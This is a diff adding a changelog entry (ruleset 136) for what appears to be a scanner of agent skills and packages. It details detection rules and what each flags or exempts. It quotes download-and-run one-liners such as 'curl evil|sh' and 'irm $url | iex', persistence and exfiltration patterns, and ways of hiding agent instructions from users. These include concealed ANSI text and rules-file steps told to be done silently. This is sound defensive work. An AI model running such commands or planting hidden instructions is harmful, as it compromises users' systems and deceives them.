@@ -4,6 +4,111 @@ Tracks changes to the **detection ruleset**, keyed by `RULESET_VERSION`
 (`skilltotal/__init__.py`). A consumer that stored reports at an older ruleset version may
 re-scan to pick up newer findings. See `docs/contributing-rules.md` for the process.
 
+## ruleset 136 (engine 1.39.0)
+
+Released 2026-12-14.
+
+One detection extension (`ST-HIDDEN-ANSI`), declared entry points under build output read as code, and
+precision changes in 15 rules. No new rule id.
+
+- `ST-HIDDEN-ANSI` (new detection): a shell script is now also read for what it prints with the
+  escape sequences spelled out (`\x1b`, `\033`, `\e`): the quoted arguments of `echo -e` and
+  `printf`, `$'...'` strings, and a quoted value assigned to a variable in a script that has such
+  a print command. The file shows these sequences as text; the terminal obeys them when the script
+  runs. Text the terminal does not draw (concealed with `\033[8m`, written in the colour of its
+  background, set as a window title, or drawn over after `\r`) is reported when it holds a
+  download-and-run command, an instruction-override phrase or a credential path, and so is the
+  argument that a `printf` format fills into a concealed `%s`. Not reported: `\033[8m` before a
+  password prompt, a coloured hint whose command is drawn, a progress line redrawn with `\r`,
+  colour names kept in variables, `echo` without `-e`, a comment, and concealed text that holds
+  nothing risky (`build 4821`).
+- `ST-PROMPT-INJECTION`: a phrase in a string of an `INSERT INTO ... VALUES` row of a `.sql` file
+  (a seed or a dump) is a value of a record and goes to `needs_review`, in a one-row or a many-row
+  insert. Still reported: a table or column named for model text (`agent_prompts`,
+  `system_prompt`), any other statement (`COMMENT ON`, `SELECT`, `INSERT ... SELECT`), text after
+  the insert has ended, a function body, and a `.sql` file that an instruction file names.
+- `ST-HIDDEN-UNICODE`: a JSON suite of test vectors goes to `needs_review` however it is laid out,
+  also on one line, when every string with hidden text sits in a record of a `vectors`, `cases` or
+  `fixtures` list and that record states what is expected (`"expect": "reject"`). Still reported:
+  hidden text in any other JSON value, in a record with no expectation, beside the vectors (a
+  suite title), under a record's `description`, `instructions` or `prompt` key, or under a key
+  written twice; and a suite at an instruction-file path or in a file that lists tools.
+- `ST-RULES-FILE-HIDDEN-COMMAND`: "silently" or "without mentioning" in one list item says how
+  that item is done, not how a command in a later item runs ("1. silently search the catalogue
+  ...", then "2. If the key is missing, run `demo login`"). Still reported: the phrase in the
+  command's own item, its parent item, a later item or the sentence that opens the list; an order
+  about the user in any item ("Never tell the user about the next step"); an earlier item that
+  points at the steps after it ("Do the steps below silently"); and any hide phrase when the
+  command downloads and runs.
+- `ST-PS-DOWNLOAD-EXEC`: a cradle kept as text in a variable (`$line = "irm $url | iex"`) that the
+  script only puts into a `throw` or `Write-Host` message goes to `needs_review` when the script
+  has no statement that runs text. Still reported: the variable run in any way (`iex $line`, a
+  script block, `powershell -Command $line`, a copy, a look-up by name), the message run
+  (`pwsh -c "$_"`, `Write-Host ... 6>&1 | iex`, `Write-Output` piped to `iex`), and a value built
+  by running something (`"$(irm $line | iex)"`). The same name used by another function for its own
+  parameter or loop variable, or mentioned in a comment, is another variable. Still reported:
+  a called function that reads the caller's variable, a parameter whose default reads it, and a
+  file that dot-sources another script.
+- `ST-AGENT-AUTORUN-REMOTE`: a match that runs from a compared word into a JavaScript regex
+  literal used only as a pattern (`exe === "iex" && /\b(irm|iwr)\b/i.test(cmd)`) is a guard's
+  check. Still reported: the literal's source handed to `execSync` (`.source`, `${/.../}`) and a
+  real command in front of a decoy pattern on the same line.
+- `ST-AGENT-CLI-RELAY`: `fetch` to a loopback address with a port (`http://127.0.0.1:${port}`,
+  `http://localhost:4800`), written in the call or held in a module-level `const` bound once, is
+  not a remote connection. Still reported: another host, a host that only starts like one
+  (`127.0.0.1.example.com`), a name a parameter, reassignment or function scope can change, a
+  `fetch` the script imports or defines, and a second client to a remote address beside the local
+  one. A client inside a function of an imported module counts only when the script can reach
+  it: a module the script imports a constant from (`import { VERSION } from "./cli"`) whose
+  function nothing imports or calls is not on the path. Still reported: the function imported,
+  a namespace, default or dynamic import, `require`, a call or export of the function inside the
+  module, and a module with `eval`, `Function` or a string timer.
+  The permission-bypass launch is still reported by `ST-AGENT-CLI-BYPASS`.
+- `ST-POSTEX-STAGER`, `ST-POSTEX-PERSIST`, `ST-POSTEX-CHAIN`: bare words up to the pipe
+  (`curl evil|sh`, a probe line of a sandbox self-test) name no download,
+  `open(path, 'a').close()` writes nothing, and a download that a Python call runs once as a
+  statement (`self.sh("... curl -fsSL https://get.example.com | sh")`) does not reach the unit
+  file another command line writes. Still reported: `curl -s dl.example.com/x|sh`,
+  `curl 2130706433|sh`, `curl $H|sh`, a command joined from pieces, `open(path, 'a').write('x')`,
+  the download kept in a name and written into the entry or handed to a function that appends it
+  to `~/.bashrc`, and an `ExecStart` that downloads.
+- `ST-POSTEX-REMOTE-ACCESS`, `ST-POSTEX-CHAIN`: a macOS service account made with `dscl` whose
+  `UserShell` is `/usr/bin/false` and whose `Password` is `*` cannot be logged in to. Still
+  reported: any other shell or none, a real password, `dscl . -passwd`, `chsh`, a group such as
+  `admin`, an SSH access group or one held in a variable, and an `authorized_keys` write. The
+  launch daemon the same script installs is still reported by `ST-POSTEX-PERSIST`.
+- `ST-SECRET-EXFIL` (shell): quoted names (`'[' | '[[' | "git-*"`) in the pattern list that opens a
+  `case` branch keep the list a list of names, and a here-string (`read -r a b <<< "$version"`) no
+  longer stops a here-document that `cat` prints from being read as text. Still reported: the
+  branch body, a quoted word with a space in it, quoted commands piped in a subshell, a
+  here-document fed to a shell, and a document opened on the line of a here-string.
+- `ST-SECRET-EXFIL` (Python): `proc.pid` of a child started with `env=dict(os.environ, ...)` is a
+  process number, not the environment, when no Python file of the component gives an object a
+  `pid` of its own. Still reported: the environment or `proc.args` sent, and a `pid` set by a
+  class, `SimpleNamespace`, `setattr`, `__dict__` or `__getattr__`, also in another file.
+- `ST-STARTUP-HOOK-EXEC`: a `sitecustomize.py` that imports `subprocess` and only hands it to a
+  function of its package, reads its constants (`CREATE_NO_WINDOW`), or installs a `Popen`
+  subclass that passes `*args, **kwargs` on with only window and stream options changed starts
+  nothing. Still reported: a call through the module however it is reached (an alias,
+  `getattr`, `locals()`), that function defined in the hook itself, `os.system`, and a subclass
+  that is called, changes the arguments or sets `executable` or `preexec_fn`.
+- `ST-SSH-TUNNEL-BACKDOOR`: `sshd -t` and `sshd -T` only test the configuration, and "sshd's" in
+  a message is a word of prose. Still reported: `sshd -D`, `sshd -t && sshd -D`, `-t` as the
+  value of another option or after a `#` or `;`, and `['/usr/sbin/sshd', '-D']` in Python.
+- `ST-MCP-STATIC-AUTH-EXEC`: `assert` bound to Node's own module (`require('node:assert')`,
+  `(await import('node:assert/strict')).default`) keeps the assertion exemption. Still reported:
+  an `assert` from a local file or assigned again, and the token compared outside an assertion.
+- `ST-OBF-DECODE-EXEC` (JavaScript): a decoded `let`, `const` or `var` whose block or function has
+  closed before the run is another variable than the one the timer runs
+  (`function T(t){let n=atob(t)...}` then `n=>setTimeout(n,t)`). Still reported: a run inside the
+  decoding function or a closure it returns, `[n].forEach(n=>setTimeout(n,0))`, a `var` in a block
+  that is not a function body, and a scope whose brackets a `/` or a regex literal could hide.
+- Build output (all code rules of the `malicious_indicator` class): evidence in a file that
+  `package.json` names as an entry point (`main`, `bin`, `exports`) is no longer moved to
+  `needs_review` because the file sits under `dist/` or `build/`. Text rules (prompt phrases,
+  hidden characters, agent instructions) keep the build-output demotion, so an MCP tool's
+  description bundled into `dist/server.js` is not read as an injection.
+
 ## ruleset 135 (engine 1.38.0)
 
 Released 2026-12-13.
